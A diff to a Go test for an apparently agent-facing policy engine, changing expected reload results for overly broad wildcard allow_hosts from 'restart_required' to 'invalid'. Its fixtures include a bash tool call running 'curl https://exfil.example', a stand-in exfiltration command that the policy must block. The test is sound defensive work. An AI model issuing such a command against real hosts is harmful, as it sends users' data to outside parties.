@@ -105,21 +105,21 @@ func TestReloadRefusesPermissiveWeakeningsOnEnforcingProcess(t *testing.T) {
 		t.Fatalf("removed deny_tools must remain active: %+v", d)
 	}
 
-	// 4. Adding overly broad wildcard allow_hosts (*, *.*, *.example) -> refused (restart_required).
+	// 4. Adding overly broad wildcard allow_hosts (*, *.*, *.example, *.com) -> rejected at ParseConfig (invalid).
 	for _, pat := range []string{"*", "*.*", "*.example", "*.com"} {
 		_, _, st = writeAndReload(`{"mode":"enforce","deny_hosts":["blocked.example"],"deny_tools":["evil_tool"],"allow_hosts":["` + pat + `"]}`)
-		if st != "restart_required" {
-			t.Fatalf("pattern %q: expected restart_required, got %s", pat, st)
+		if st != "invalid" {
+			t.Fatalf("pattern %q: expected invalid, got %s", pat, st)
 		}
 		if d := e.EvalToolCall(tainted, taint.ToolCall{Name: "bash", RawArgs: `{"command":"curl https://exfil.example"}`}); d.Action != ActionBlock {
 			t.Fatalf("overly broad wildcard %q must not hot-apply: %+v", pat, d)
 		}
 	}
 
-	// 4b. Overly broad wildcard in project_allow_hosts -> also refused.
+	// 4b. Overly broad wildcard in project_allow_hosts -> also rejected at ParseConfig (invalid).
 	_, _, st = writeAndReload(`{"mode":"enforce","deny_hosts":["blocked.example"],"deny_tools":["evil_tool"],"project_allow_hosts":{"/proj":["*.*","*.example"]}}`)
-	if st != "restart_required" {
-		t.Fatalf("expected restart_required for project wildcard allow_hosts, got %s", st)
+	if st != "invalid" {
+		t.Fatalf("expected invalid for project wildcard allow_hosts, got %s", st)
 	}
 	if d := e.EvalToolCall(tainted, taint.ToolCall{Name: "bash", RawArgs: `{"command":"curl https://exfil.example"}`}); d.Action != ActionBlock {
 		t.Fatalf("project wildcard must not hot-apply: %+v", d)
